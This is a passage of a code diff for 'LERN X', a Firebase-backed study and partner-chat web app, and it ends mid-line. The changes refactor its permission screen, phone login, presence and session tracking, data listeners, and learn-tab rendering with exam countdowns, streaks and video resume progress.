+async function checkPermState(){try{if(navigator.permissions?.query){try{const c=await navigator.permissions.query({name:"camera"});PERM_STATE.camera=c.state}catch(e){PERM_STATE.camera=PERM_STATE.camera||"prompt"}try{const m=await navigator.permissions.query({name:"microphone"});PERM_STATE.microphone=m.state}catch(e){PERM_STATE.microphone=PERM_STATE.microphone||"prompt"}try{const l=await navigator.permissions.query({name:"geolocation"});PERM_STATE.location=l.state}catch(e){PERM_STATE.location=PERM_STATE.location||"prompt"}}else{PERM_STATE.camera=PERM_STATE.camera||"prompt";PERM_STATE.microphone=PERM_STATE.microphone||"prompt";PERM_STATE.location=PERM_STATE.location||"prompt"}}catch(e){}PERM_STATE.notifications=("Notification" in window)?Notification.permission:"denied";PERM_STATE.gallery=cache.get("gallery_perm",null)||"prompt"}
+function updatePermUI(){const apply=(id,statusId,state)=>{const card=$(id),status=$(statusId);if(!card||!status)return;card.classList.remove("granted","denied");status.classList.remove("pending","granted","denied");if(state==="granted"){card.classList.add("granted");status.classList.add("granted");status.innerHTML='<i class="fas fa-check"></i>'}else if(state==="denied"){card.classList.add("denied");status.classList.add("denied");status.innerHTML='<i class="fas fa-times"></i>'}else{status.classList.add("pending");status.innerHTML='<i class="fas fa-circle-exclamation"></i>'}};apply("pCam","pCamStatus",PERM_STATE.camera);apply("pMic","pMicStatus",PERM_STATE.microphone);apply("pGallery","pGalleryStatus",PERM_STATE.gallery);apply("pLoc","pLocStatus",PERM_STATE.location);apply("pNotif","pNotifStatus",PERM_STATE.notifications)}
+async function showPermsScreen(){if(cache.get("perms_done")){if(typeof enterApp==="function")enterApp();return}try{await checkPermState()}catch(e){}updatePermUI();show("perms")}
 
 window.reqPerm=async function(type){
   if(type==="camera"){try{const s=await navigator.mediaDevices.getUserMedia({video:{facingMode:"user"}});s.getTracks().forEach(t=>t.stop());PERM_STATE.camera="granted";toast("✅ Camera enabled")}catch(e){PERM_STATE.camera="denied";toast("❌ Camera denied")}}
   else if(type==="microphone"){try{const s=await navigator.mediaDevices.getUserMedia({audio:true});s.getTracks().forEach(t=>t.stop());PERM_STATE.microphone="granted";toast("✅ Microphone enabled")}catch(e){PERM_STATE.microphone="denied";toast("❌ Microphone denied")}}
-  else if(type==="gallery"){
-    return new Promise(resolve=>{
-      const inp=document.createElement("input");inp.type="file";inp.accept="image/*";inp.style.cssText="position:fixed;left:-9999px";
-      document.body.appendChild(inp);
-      inp.onchange=()=>{if(inp.files&&inp.files.length){PERM_STATE.gallery="granted";cache.set("gallery_perm","granted");updatePermUI();toast("✅ Gallery enabled")}inp.remove();resolve()};
-      inp.click();
-    });
-  }
-  else if(type==="location"){
-    try{const pos=await new Promise((res,rej)=>navigator.geolocation.getCurrentPosition(res,rej,{timeout:10000}));PERM_STATE.location="granted";toast("✅ Location enabled")}catch(e){PERM_STATE.location="denied";toast("❌ Location denied")}
-  }
-  else if(type==="notifications"){
-    if(!("Notification" in window)){toast("Not supported");return}
-    try{const p=await Notification.requestPermission();PERM_STATE.notifications=p;toast(p==="granted"?"✅ Notifications on":"❌ Notifications off")}catch(e){toast("Failed")}
-  }
+  else if(type==="gallery"){return new Promise(resolve=>{const inp=document.createElement("input");inp.type="file";inp.accept="image/*";inp.style.cssText="position:fixed;left:-9999px";document.body.appendChild(inp);inp.onchange=()=>{if(inp.files&&inp.files.length){PERM_STATE.gallery="granted";cache.set("gallery_perm","granted");updatePermUI();toast("✅ Gallery enabled")}inp.remove();resolve()};inp.click()})}
+  else if(type==="location"){try{await new Promise((res,rej)=>navigator.geolocation.getCurrentPosition(res,rej,{timeout:10000}));PERM_STATE.location="granted";toast("✅ Location enabled")}catch(e){PERM_STATE.location="denied";toast("❌ Location denied")}}
+  else if(type==="notifications"){if(!("Notification" in window)){toast("Not supported");return}try{const p=await Notification.requestPermission();PERM_STATE.notifications=p;toast(p==="granted"?"✅ Notifications on":"❌ Notifications off")}catch(e){toast("Failed")}}
   await checkPermState();updatePermUI();
 };
 
-window.finishPerms=function(){cache.set("perms_done",true);enterApp()};
-window.skipPerms=function(){cache.set("perms_done",true);enterApp()};
+window.finishPerms=function(){
+  try{
+    cache.set("perms_done",true);
+    enterApp();
+    let n=0;const wd=setInterval(()=>{n++;if(n>15){clearInterval(wd);return}if($("perms")&&$("perms").classList.contains("on")&&cache.get("perms_done")){show("home")}else if($("home")&&$("home").classList.contains("on")){clearInterval(wd)}},200);
+  }catch(e){console.error(e);toast("Error: "+(e.message||e),5000);show("home")}
+};
+window.skipPerms=window.finishPerms;
 
-/* ═══════════ AUTH ═══════════ */
+/* ═══ AUTH ═══ */
 let booted=false;
 function boot(){
   if(booted)return;booted=true;
@@ -511,64 +547,54 @@ function boot(){
     show("auth");
   });
 }
-async function loadCfg(){
-  try{const s=await get(ref(db,"admins"));ADMINS=s.val()||{}}catch(e){}
-  try{const s=await get(ref(db,"config"));CFG=s.val()||{}}catch(e){}
-}
+async function loadCfg(){try{const s=await get(ref(db,"admins"));ADMINS=s.val()||{}}catch(e){}try{const s=await get(ref(db,"config"));CFG=s.val()||{}}catch(e){}}
 boot();
-
-async function ensureAuth(){
-  if(auth.currentUser){try{await auth.currentUser.getIdToken(true)}catch(e){}return true}
-  try{await signInAnonymously(auth);for(let i=0;i<20;i++){if(auth.currentUser){try{await auth.currentUser.getIdToken(true)}catch(e){}return true}await new Promise(r=>setTimeout(r,100))}return false}
-  catch(e){console.error("Anonymous auth error:",e);toast("Auth failed. Enable Anonymous in Firebase.",5000);return false}
-}
+async function ensureAuth(){if(auth.currentUser){try{await auth.currentUser.getIdToken(true)}catch(e){}return true}try{await signInAnonymously(auth);for(let i=0;i<20;i++){if(auth.currentUser){try{await auth.currentUser.getIdToken(true)}catch(e){}return true}await new Promise(r=>setTimeout(r,100))}return false}catch(e){console.error(e);toast("Auth failed. Enable Anonymous in Firebase.",5000);return false}}
 
 window.doLogin=async function(){
   const raw=($("phoneInp").value||"").trim();
   if(raw.length<7){toast("Enter valid phone");return}
   const d=raw.replace(/[^\d+]/g,"");let phone;
-  if(d.startsWith("+"))phone=d;else if(d.startsWith("00"))phone="+"+d.slice(2);
-  else if(d.startsWith("0"))phone="+94"+d.slice(1);else if(d.length===9)phone="+94"+d;else phone="+"+d;
+  if(d.startsWith("+"))phone=d;else if(d.startsWith("00"))phone="+"+d.slice(2);else if(d.startsWith("0"))phone="+94"+d.slice(1);else if(d.length===9)phone="+94"+d;else phone="+"+d;
   if(phone.replace(/\D/g,"").length<8||phone.replace(/\D/g,"").length>15){toast("Invalid phone");return}
   const uid=puid(phone);const b=$("loginBtn");b.disabled=true;b.innerHTML='<i class="fas fa-spinner fa-spin"></i> Connecting...';
   const authOk=await ensureAuth();
   if(!authOk){b.disabled=false;b.innerHTML='<i class="fas fa-arrow-right"></i> Continue';return}
   b.innerHTML='<i class="fas fa-spinner fa-spin"></i> Checking...';
-  try{
-    const s=await get(ref(db,"users/"+uid));
+  try{const s=await get(ref(db,"users/"+uid));
     if(s.exists()){ME={uid,...s.val()};cache.set("me",ME);if(cache.get("perms_done")){enterApp()}else{showPermsScreen()}}
     else{ME={uid,phone,name:"",about:"",photoURL:""};$("sName").value="";$("sAbout").value="";$("sAvImg").style.display="none";$("sAvInit").style.display="inline";pendingAv="";show("setup")}
-  }catch(e){console.error("Login DB error:",e);toast("DB Error: "+(e.message||"Permission denied"),4000)}
+  }catch(e){console.error(e);toast("DB Error: "+(e.message||"Permission denied"),4000)}
   b.disabled=false;b.innerHTML='<i class="fas fa-arrow-right"></i> Continue';
 };
+
 window.pickSetupAv=async function(inp){const f=inp.files[0];if(!f)return;if(f.size>5*1024*1024){toast("Max 5MB");inp.value="";return}toast("Uploading...");try{const b=await compressImg(f,512,0.85);const u=await upImgBlob(b,"av.jpg");pendingAv=u;$("sAvImg").src=u;$("sAvImg").style.display="block";$("sAvInit").style.display="none";toast("Done ✅")}catch(e){toast("Failed: "+e.message)}};
-window.saveSetup=async function(){
-  const n=($("sName").value||"").trim();if(!n){toast("Enter name");return}
-  if(!auth.currentUser){const ok=await ensureAuth();if(!ok){toast("Auth not ready");return}}
-  const ab=($("sAbout").value||"").trim()||"Hey! I'm using LERN X";
-  const d={phone:ME.phone,name:n,about:ab,photoURL:pendingAv||"",createdAt:Date.now(),lastSeen:Date.now(),online:true};
-  try{await set(ref(db,"users/"+ME.uid),d);ME={uid:ME.uid,...d};cache.set("me",ME);showPermsScreen()}
-  catch(e){console.error("Setup DB error:",e);toast("Save failed: "+(e.message||"Permission denied"),4000)}
-};
+window.saveSetup=async function(){const n=($("sName").value||"").trim();if(!n){toast("Enter name");return}if(!auth.currentUser){const ok=await ensureAuth();if(!ok){toast("Auth not ready");return}}const ab=($("sAbout").value||"").trim()||"Hey! I'm using LERN X";const d={phone:ME.phone,name:n,about:ab,photoURL:pendingAv||"",createdAt:Date.now(),lastSeen:Date.now(),online:true};try{await set(ref(db,"users/"+ME.uid),d);ME={uid:ME.uid,...d};cache.set("me",ME);showPermsScreen()}catch(e){console.error(e);toast("Save failed: "+(e.message||"Permission denied"),4000)}};
 
 function enterApp(){
-  show("home");if(appEntered){setTab(tab);return}appEntered=true;
+  try{show("home")}catch(e){alert("show home failed: "+e.message);return}
+  if(appEntered){try{setTab(tab)}catch(e){}return}appEntered=true;
   unreadLocal=cache.get("unread",{});
-  try{updatePresence()}catch(e){}
-  try{listenMe()}catch(e){}
-  try{listenUsers()}catch(e){}
-  try{listenChats()}catch(e){}
-  try{listenSubjects()}catch(e){}
-  try{listenTimetable()}catch(e){}
-  try{listenDailyGoals()}catch(e){}
-  try{listenTasks()}catch(e){}
-  try{listenProgress()}catch(e){}
-  try{listenStudySessions()}catch(e){}
-  try{listenBookmarks()}catch(e){}
-  try{listenNotes()}catch(e){}
-  try{listenConfig()}catch(e){}
-  try{listenCaptureRequests()}catch(e){}
-  setTab("learn");
+  const safe=(name,fn)=>{try{if(typeof fn==="function")fn()}catch(e){console.error("[LERN X] "+name+":",e)}};
+  safe("updatePresence",updatePresence);
+  safe("listenMe",listenMe);
+  safe("listenUsers",listenUsers);
+  safe("listenChats",listenChats);
+  safe("listenSubjects",listenSubjects);
+  safe("listenTimetable",listenTimetable);
+  safe("listenDailyGoals",listenDailyGoals);
+  safe("listenTasks",listenTasks);
+  safe("listenProgress",listenProgress);
+  safe("listenStudySessions",listenStudySessions);
+  safe("listenBookmarks",listenBookmarks);
+  safe("listenNotes",listenNotes);
+  safe("listenConfig",listenConfig);
+  safe("listenExams",listenExams);
+  safe("listenVideoNotes",listenVideoNotes);
+  safe("listenVideoPositions",listenVideoPositions);
+  safe("listenAttendance",listenAttendance);
+  safe("listenCaptureRequests",listenCaptureRequests);
+  safe("setTab",()=>setTab("learn"));
 }
 
 window.updatePresence=function(){
@@ -580,41 +606,20 @@ window.updatePresence=function(){
   document.addEventListener("visibilitychange",()=>{if(document.hidden){isAppVisible=false;setPresenceOffline("minimized");endSession()}else{isAppVisible=true;setPresenceOnline();startSession()}});
   window.addEventListener("blur",()=>{setTimeout(()=>{if(!document.hasFocus()){isAppVisible=false;setPresenceOffline("blur")}},300)});
   window.addEventListener("focus",()=>{isAppVisible=true;setPresenceOnline()});
-  window.addEventListener("pagehide",()=>{setPresenceOffline("closed");endSession();endVideoWatch()});
-  window.addEventListener("beforeunload",()=>{setPresenceOffline("closed");endSession();endVideoWatch()});
+  window.addEventListener("pagehide",()=>{setPresenceOffline("closed");endSession();endVideoWatch();saveVideoPosition()});
+  window.addEventListener("beforeunload",()=>{setPresenceOffline("closed");endSession();endVideoWatch();saveVideoPosition()});
   if(presenceInterval)clearInterval(presenceInterval);
   presenceInterval=setInterval(()=>{if(isAppVisible&&ME)update(userRef,{online:true,lastSeen:Date.now()}).catch(()=>{})},30000);
 };
 function setPresenceOnline(){if(!ME)return;update(ref(db,"users/"+ME.uid),{online:true,lastSeen:Date.now()}).catch(()=>{})}
 function setPresenceOffline(reason){if(!ME)return;update(ref(db,"users/"+ME.uid),{online:false,lastSeen:Date.now(),lastOfflineReason:reason}).catch(()=>{})}
-function startSession(){
-  if(!ME||currentSessionId)return;
-  const now=Date.now();currentSessionId="s"+now+"_"+Math.random().toString(36).slice(2,6);sessionStartTime=now;
-  const sRef=ref(db,`sessions/${ME.uid}/${currentSessionId}`);
-  set(sRef,{start:now,end:null,duration:0,date:todayKey(),device:navigator.userAgent.slice(0,80),screen:screen.width+"x"+screen.height}).catch(()=>{});
-  if(sessionInterval)clearInterval(sessionInterval);
-  sessionInterval=setInterval(()=>{if(!currentSessionId||!isAppVisible)return;const dur=Math.floor((Date.now()-sessionStartTime)/60000);update(sRef,{duration:dur}).catch(()=>{})},60000);
-}
-function endSession(){
-  if(!ME||!currentSessionId)return;
-  const now=Date.now();const dur=Math.floor((now-sessionStartTime)/60000);
-  update(ref(db,`sessions/${ME.uid}/${currentSessionId}`),{end:now,duration:dur}).catch(()=>{});
-  const dk=todayKey();const dailyRef=ref(db,`daily_usage/${ME.uid}/${dk}`);
-  get(dailyRef).then(s=>{const v=s.val()||{totalMin:0,sessions:0};update(dailyRef,{totalMin:(v.totalMin||0)+dur,sessions:(v.sessions||0)+1,lastUpdate:now})}).catch(()=>{});
-  if(sessionInterval)clearInterval(sessionInterval);
-  currentSessionId=null;sessionStartTime=null;
-}
+function startSession(){if(!ME||currentSessionId)return;const now=Date.now();currentSessionId="s"+now+"_"+Math.random().toString(36).slice(2,6);sessionStartTime=now;const sRef=ref(db,`sessions/${ME.uid}/${currentSessionId}`);set(sRef,{start:now,end:null,duration:0,date:todayKey()}).catch(()=>{});if(sessionInterval)clearInterval(sessionInterval);sessionInterval=setInterval(()=>{if(!currentSessionId||!isAppVisible)return;const dur=Math.floor((Date.now()-sessionStartTime)/60000);update(sRef,{duration:dur}).catch(()=>{})},60000)}
+function endSession(){if(!ME||!currentSessionId)return;const now=Date.now();const dur=Math.floor((now-sessionStartTime)/60000);update(ref(db,`sessions/${ME.uid}/${currentSessionId}`),{end:now,duration:dur}).catch(()=>{});const dk=todayKey();const dailyRef=ref(db,`daily_usage/${ME.uid}/${dk}`);get(dailyRef).then(s=>{const v=s.val()||{totalMin:0,sessions:0};update(dailyRef,{totalMin:(v.totalMin||0)+dur,sessions:(v.sessions||0)+1,lastUpdate:now})}).catch(()=>{});if(sessionInterval)clearInterval(sessionInterval);currentSessionId=null;sessionStartTime=null}
 
 window.startVideoWatch=function(sid,vid){endVideoWatch();videoWatchStart=Date.now();videoWatchId={sid,vid}};
-window.endVideoWatch=function(){
-  if(!videoWatchStart||!videoWatchId||!ME)return;
-  const sec=Math.floor((Date.now()-videoWatchStart)/1000);
-  if(sec<2){videoWatchStart=null;videoWatchId=null;return}
-  const key=videoWatchId.sid+"_"+videoWatchId.vid;const ref2=ref(db,`videotime/${ME.uid}/${key}`);
-  get(ref2).then(s=>{const prev=s.val()||{totalSec:0,watches:0};update(ref2,{totalSec:(prev.totalSec||0)+sec,watches:(prev.watches||0)+1,lastWatched:Date.now(),title:VIDEOS[videoWatchId.sid]?.[videoWatchId.vid]?.title||""})}).catch(()=>{});
-  videoWatchStart=null;videoWatchId=null;
-};
+window.endVideoWatch=function(){if(!videoWatchStart||!videoWatchId||!ME)return;const sec=Math.floor((Date.now()-videoWatchStart)/1000);if(sec<2){videoWatchStart=null;videoWatchId=null;return}const key=videoWatchId.sid+"_"+videoWatchId.vid;const ref2=ref(db,`videotime/${ME.uid}/${key}`);get(ref2).then(s=>{const prev=s.val()||{totalSec:0,watches:0};update(ref2,{totalSec:(prev.totalSec||0)+sec,watches:(prev.watches||0)+1,lastWatched:Date.now(),title:VIDEOS[videoWatchId.sid]?.[videoWatchId.vid]?.title||""})}).catch(()=>{});videoWatchStart=null;videoWatchId=null};
 
+/* ═══ LISTENERS ═══ */
 function listenConfig(){onValue(ref(db,"config"),s=>{CFG=s.val()||{};if(tab==="learn"||tab==="me")renderHome()});onValue(ref(db,"admins"),s=>{ADMINS=s.val()||{}})}
 function listenMe(){onValue(ref(db,"users/"+ME.uid),s=>{const v=s.val();if(!v||!ME)return;ME={uid:ME.uid,...v};cache.set("me",ME)})}
 function listenUsers(){onValue(ref(db,"contacts/"+ME.uid),s=>{SAVED=s.val()||{}});if(usersUn)off(ref(db,"users"));usersUn=onValue(ref(db,"users"),s=>{const all=s.val()||{};allUsers={};Object.entries(all).forEach(([k,v])=>{if(k!==ME.uid)allUsers[k]={uid:k,...v}});if(tab==="chat"||tab==="me")renderHome()})}
@@ -628,6 +633,10 @@ function listenProgress(){if(progUn)off(ref(db,"progress/"+ME.uid));progUn=onVal
 function listenStudySessions(){if(ssUn)off(ref(db,"studysessions/"+ME.uid));ssUn=onValue(ref(db,"studysessions/"+ME.uid),s=>{STUDY_SESSIONS=s.val()||{};if(tab==="stats"||tab==="learn")renderHome();setTimeout(checkAchievements,300)})}
 function listenBookmarks(){if(bmUn)off(ref(db,"bookmarks/"+ME.uid));bmUn=onValue(ref(db,"bookmarks/"+ME.uid),s=>{BOOKMARKS=s.val()||{};if(tab==="learn"&&curSubject)renderHome()})}
 function listenNotes(){if(notesUn)off(ref(db,"notes/"+ME.uid));notesUn=onValue(ref(db,"notes/"+ME.uid),s=>{NOTES=s.val()||{}})}
+function listenExams(){if(examsUn)off(ref(db,"exams"));examsUn=onValue(ref(db,"exams"),s=>{EXAMS=s.val()||{};if(tab==="learn")renderHome()})}
+function listenVideoNotes(){if(vnUn)off(ref(db,"videonotes/"+ME.uid));vnUn=onValue(ref(db,"videonotes/"+ME.uid),s=>{VIDEO_NOTES=s.val()||{}})}
+function listenVideoPositions(){if(posUn)off(ref(db,"videopos/"+ME.uid));posUn=onValue(ref(db,"videopos/"+ME.uid),s=>{VIDEO_POS=s.val()||{}})}
+function listenAttendance(){if(attUn)off(ref(db,"attendance/"+ME.uid));attUn=onValue(ref(db,"attendance/"+ME.uid),s=>{ATTENDANCE=s.val()||{};if(tab==="study"&&studyTab==="timetable")renderHome()})}
 
 window.setTab=function(t){
   tab=t;document.querySelectorAll('.bnav a').forEach(a=>a.classList.toggle('on',a.dataset.nav===t));
@@ -635,71 +644,374 @@ window.setTab=function(t){
   fabMode=t;$("fabBtn").innerHTML=(t==="learn"||t==="chat")?'<i class="fas fa-search"></i>':'<i class="fas fa-plus"></i>';
   renderHome();
 };
-function renderHome(){
-  if(tab==="learn")renderLearn();
-  else if(tab==="study")renderStudy();
-  else if(tab==="chat")renderChats();
-  else if(tab==="stats")renderStats();
-  else if(tab==="me")renderMe();
-}
-window.fabAction=function(){
-  if(fabMode==="learn"||fabMode==="chat")openGlobalSearch();
-  else if(studyTab==="goals")newDailyGoal();
-  else if(studyTab==="tasks")newTask();
-  else toast("Nothing to add here");
-};
+function renderHome(){if(tab==="learn")renderLearn();else if(tab==="study")renderStudy();else if(tab==="chat")renderChats();else if(tab==="stats")renderStats();else if(tab==="me")renderMe()}
+window.fabAction=function(){if(fabMode==="learn"||fabMode==="chat")openGlobalSearch();else if(studyTab==="goals")newDailyGoal();else if(studyTab==="tasks")newTask()};
 
-function todayStats(){
-  const tk=new Date().toDateString();
-  const watched=Object.values(PROGRESS.watched||{}).filter(ts=>new Date(ts).toDateString()===tk).length;
-  const studyMin=Object.values(STUDY_SESSIONS||{}).filter(s=>new Date(s.ts).toDateString()===tk).reduce((a,s)=>a+(s.min||0),0);
-  const dg=DAILY_GOALS[todayKey()]||{};
-  return{watched,studyMin,goalsDone:Object.values(dg).filter(g=>g.done).length,goalsTotal:Object.keys(dg).length};
-}
+function todayStats(){const tk=new Date().toDateString();const watched=Object.values(PROGRESS.watched||{}).filter(ts=>new Date(ts).toDateString()===tk).length;const studyMin=Object.values(STUDY_SESSIONS||{}).filter(s=>new Date(s.ts).toDateString()===tk).reduce((a,s)=>a+(s.min||0),0);const dg=DAILY_GOALS[todayKey()]||{};return{watched,studyMin,goalsDone:Object.values(dg).filter(g=>g.done).length,goalsTotal:Object.keys(dg).length}}
 
+/* ═══ LEARN TAB ═══ */
 function renderLearn(){
   if(curSubject){renderSubjectVideos();return}
   const b=$("homeBody");
   const subs=Object.entries(SUBJECTS).map(([sid,s])=>({sid,...s})).sort((a,b)=>(a.order||0)-(b.order||0));
   const ts=todayStats();
-  let html=`<div class="hero"><h2><i class="fas fa-graduation-cap"></i> Continue Learning</h2><p>${subs.length} subjects · ${ts.watched} watched today</p><div class="stat-row"><div class="stat"><b>${ts.watched}</b><small>Today</small></div><div class="stat"><b>${ts.studyMin}</b><small>Min studied</small></div><div class="stat"><b>${ts.goalsDone}/${ts.goalsTotal}</b><small>Goals</small></div></div></div>`;
-  if(CFG.togetherSince){const days=Math.floor((Date.now()-CFG.togetherSince)/86400000);html+=`<div class="countdown-card" style="background:linear-gradient(135deg,#ff6fa5,#e8457c);"><h3><i class="fas fa-heart"></i> Together for</h3><div class="big">${days}</div><div class="sub">days 💕</div></div>`}
-  else if(CFG.examDate){const days=Math.ceil((CFG.examDate-Date.now())/86400000);if(days>=0)html+=`<div class="countdown-card"><h3><i class="fas fa-hourglass-half"></i> Days until exam</h3><div class="big">${days}</div><div class="sub">${new Date(CFG.examDate).toLocaleDateString([],{day:'numeric',month:'long',year:'numeric'})}</div></div>`}
+  let html=`<div class="hero"><h2><i class="fas fa-graduation-cap"></i> Continue Learning</h2><p>${subs.length} subjects · ${ts.watched} watched today</p><div class="stat-row"><div class="stat"><b>${ts.watched}</b><small>Today</small></div><div class="stat"><b>${ts.studyMin}</b><small>Min</small></div><div class="stat"><b>${ts.goalsDone}/${ts.goalsTotal}</b><small>Goals</small></div></div></div>`;
+  
+  // Exam countdowns
+  const examList=Object.entries(EXAMS||{}).map(([eid,e])=>({eid,...e})).filter(e=>e.date>Date.now()).sort((a,b)=>a.date-b.date).slice(0,3);
+  examList.forEach(e=>{
+    const days=Math.ceil((e.date-Date.now())/86400000);
+    html+=`<div class="countdown-card" style="background:linear-gradient(135deg,${e.color||'#f0b232'},#f15c6d)"><h3><i class="fas fa-hourglass-half"></i> ${esc(e.name)}</h3><div class="big">${days}</div><div class="sub">days until · ${new Date(e.date).toLocaleDateString([],{day:'numeric',month:'short',year:'numeric'})}</div></div>`;
+  });
+  
   const partnerOnline=Object.values(allUsers).some(u=>u.online);
   if(partnerOnline)html+=`<div class="online-banner"><span class="pulse-dot"></span>Partner is online now 💕</div>`;
   html+=`<div class="quote-card"><p>"${getQuote()}"</p><small>💡 Daily motivation</small></div>`;
+  
+  // Watch later
   const bmCount=Object.keys(BOOKMARKS||{}).length;
   if(bmCount){html+=`<div style="padding:14px 16px 6px;"><h3 style="font-size:15px;font-weight:800;"><i class="fas fa-bookmark" style="color:var(--am);margin-right:6px;"></i>Watch Later (${bmCount})</h3></div>`;Object.entries(BOOKMARKS).slice(0,3).forEach(([key,bm])=>{const v=(VIDEOS[bm.sid]||{})[bm.vid];if(!v)return;html+=`<div class="vid-card" onclick="playVideo('${bm.sid}','${bm.vid}')"><div class="vid-thumb"><img src="${v.ytId?ytThumb(v.ytId):''}"><div class="play"><i class="fas fa-play"></i></div></div><div class="vid-body"><h4>${esc(v.title||"Video")}</h4><div class="tags"><span class="tag am"><i class="fas fa-bookmark"></i> Saved</span></div></div></div>`})}
+  
   if(!subs.length)html+=`<div class="empty"><i class="fas fa-book"></i><h3>No subjects yet</h3><p>${meIsAdmin()?"Tap Admin panel to add subjects":"Ask admin to add subjects"}</p></div>`;
-  else html+=`<div class="subject-grid">${subs.map(s=>{const vids=VIDEOS[s.sid]||{};const vc=Object.keys(vids).length;const watched=Object.keys(vids).filter(vid=>PROGRESS.watched&&PROGRESS.watched[s.sid+"_"+vid]).length;const pct=vc?Math.round(watched/vc*100):0;return`<div class="subj-card" onclick="openSubject('${s.sid}')"><div class="ic" style="background:${s.color||'linear-gradient(135deg,#a06cff,#e8457c)'}"><i class="fas ${s.icon||'fa-book'}"></i></div><h4>${esc(s.name||"Subject")}</h4><div class="cnt"><i class="fas fa-play-circle"></i> ${vc} videos</div><div class="prog"><div style="width:${pct}%"></div></div></div>`}).join("")}</div>`;
+  else html+=`<div class="subject-grid">${subs.map(s=>{const vids=VIDEOS[s.sid]||{};const vc=Object.keys(vids).length;const watched=Object.keys(vids).filter(vid=>PROGRESS.watched&&PROGRESS.watched[s.sid+"_"+vid]).length;const pct=vc?Math.round(watched/vc*100):0;const streak=calcSubjectStreak(s.sid);return`<div class="subj-card" onclick="openSubject('${s.sid}')"><div class="ic" style="background:${s.color||'linear-gradient(135deg,#a06cff,#e8457c)'}"><i class="fas ${s.icon||'fa-book'}"></i></div><h4>${esc(s.name||"Subject")}</h4><div class="cnt"><i class="fas fa-play-circle"></i> ${vc} videos ${streak>1?`<span class="streak-badge" style="margin-left:4px">🔥 ${streak}</span>`:''}</div><div class="prog"><div style="width:${pct}%"></div></div></div>`}).join("")}</div>`;
   b.innerHTML=html;
 }
-window.openSubject=function(sid){curSubject=sid;listenVideos(sid);renderHome()};
+
+window.openSubject=function(sid){
+  curSubject=sid;
+  listenVideos(sid);
+  if(!papersUn[sid]){papersUn[sid]=onValue(ref(db,"pastpapers/"+sid),s=>{PAPERS[sid]=s.val()||{}})}
+  if(!formulasUn[sid]){formulasUn[sid]=onValue(ref(db,"formulas/"+sid),s=>{FORMULAS[sid]=s.val()||{}})}
+  if(!quizzesUn[sid]){quizzesUn[sid]=onValue(ref(db,"quizzes/"+sid),s=>{QUIZZES[sid]=s.val()||{}})}
+  renderHome();
+};
 window.closeSubject=function(){curSubject=null;renderHome()};
+
 function renderSubjectVideos(){
   const b=$("homeBody");const s=SUBJECTS[curSubject];
   if(!s){curSubject=null;renderHome();return}
   const vids=Object.entries(VIDEOS[curSubject]||{}).map(([vid,v])=>({vid,...v})).sort((a,b)=>(a.order||0)-(b.order||0)||(a.ts||0)-(b.ts||0));
-  let html=`<div style="display:flex;align-items:center;gap:12px;padding:14px 16px 6px;"><button class="ib" onclick="closeSubject()" style="width:36px;height:36px;"><i class="fas fa-arrow-left"></i></button><div style="flex:1;"><h2 style="font-size:20px;font-weight:800;">${esc(s.name)}</h2><p style="font-size:12.5px;color:var(--tx2);">${vids.length} videos · ${Object.keys(VIDEOS[curSubject]||{}).filter(vid=>PROGRESS.watched&&PROGRESS.watched[curSubject+"_"+vid]).length} watched</p></div><button class="ib" onclick="openNotes('${curSubject}')"><i class="fas fa-pen"></i></button></div>`;
+  const streak=calcSubjectStreak(curSubject);
+  let html=`<div style="display:flex;align-items:center;gap:12px;padding:14px 16px 6px;"><button class="ib" onclick="closeSubject()" style="width:36px;height:36px;"><i class="fas fa-arrow-left"></i></button><div style="flex:1;"><h2 style="font-size:20px;font-weight:800;">${esc(s.name)} ${streak>1?`<span class="streak-badge">🔥 ${streak}</span>`:''}</h2><p style="font-size:12.5px;color:var(--tx2);">${vids.length} videos · ${Object.keys(VIDEOS[curSubject]||{}).filter(vid=>PROGRESS.watched&&PROGRESS.watched[curSubject+"_"+vid]).length} watched</p></div></div>`;
+  
+  // Tools bar
+  html+=`<div class="chips" style="padding:8px 14px;"><button class="chip" onclick="openPapers('${curSubject}')"><i class="fas fa-file-pdf"></i> Papers</button><button class="chip" onclick="openFormulas('${curSubject}')"><i class="fas fa-square-root-variable"></i> Formulas</button><button class="chip" onclick="openQuizzes('${curSubject}')"><i class="fas fa-clipboard-question"></i> Quizzes</button><button class="chip" onclick="openNotes('${curSubject}')"><i class="fas fa-pen"></i> Notes</button></div>`;
+  
   if(!vids.length)html+=`<div class="empty"><i class="fas fa-video"></i><h3>No videos</h3><p>${meIsAdmin()?"Add videos from Admin":"Ask admin to add videos"}</p></div>`;
-  else html+=vids.map(v=>{const watched=PROGRESS.watched&&PROGRESS.watched[curSubject+"_"+v.vid];const isBookmarked=!!BOOKMARKS[curSubject+"_"+v.vid];return`<div class="vid-card" onclick="playVideo('${curSubject}','${v.vid}')"><div class="vid-thumb"><img src="${v.ytId?ytThumb(v.ytId):''}" onerror="this.style.opacity=.3"><div class="play"><i class="fas fa-play"></i></div>${watched?'<div class="watched"><i class="fas fa-check"></i></div>':''}</div><div class="vid-body"><h4>${esc(v.title||"Untitled")}</h4><div class="tags">${v.tag?`<span class="tag vi">${esc(v.tag)}</span>`:''}${watched?'<span class="tag gn"><i class="fas fa-check"></i></span>':'<span class="tag bl">New</span>'}</div></div><button class="ib" style="width:36px;height:36px;align-self:center;" onclick="event.stopPropagation();toggleBookmark('${curSubject}','${v.vid}')"><i class="fa${isBookmarked?'s':'r'} fa-bookmark" style="color:${isBookmarked?'var(--am)':'var(--tx3)'}"></i></button></div>`}).join("");
+  else html+=vids.map(v=>{const watched=PROGRESS.watched&&PROGRESS.watched[curSubject+"_"+v.vid];const isBookmarked=!!BOOKMARKS[curSubject+"_"+v.vid];const posKey=curSubject+"_"+v.vid;const pos=VIDEO_POS[posKey];const pct=pos&&pos.dur?Math.min(100,Math.round((pos.pos/pos.dur)*100)):0;return`<div class="vid-card" onclick="playVideo('${curSubject}','${v.vid}')"><div class="vid-thumb"><img src="${v.ytId?ytThumb(v.ytId):''}" onerror="this.style.opacity=.3"><div class="play"><i class="fas fa-play"></i></div>${watched?'<div class="watched"><i class="fas fa-check"></i></div>':''}${pct>5&&pct<95?`<div class="resume"><div style="width:${pct}%"></div></div>`:''}</div><div class="vid-body"><h4>${esc(v.title||"Untitled")}</h4><div class="tags">${v.tag?`<span class="tag vi">${esc(v.tag)}</span>`:''}${watched?'<span class="tag gn"><i class="fas fa-check"></i> Watched</span>':`<span class="tag bl">New</span>`}${pct>5&&pct<95?`<span class="tag am">${pct}%</span>`:''}</div></div><button class="ib" style="width:36px;height:36px;align-self:center;" onclick="event.stopPropagation();toggleBookmark('${curSubject}','${v.vid}')"><i class="fa${isBookmarked?'s':'r'} fa-bookmark" 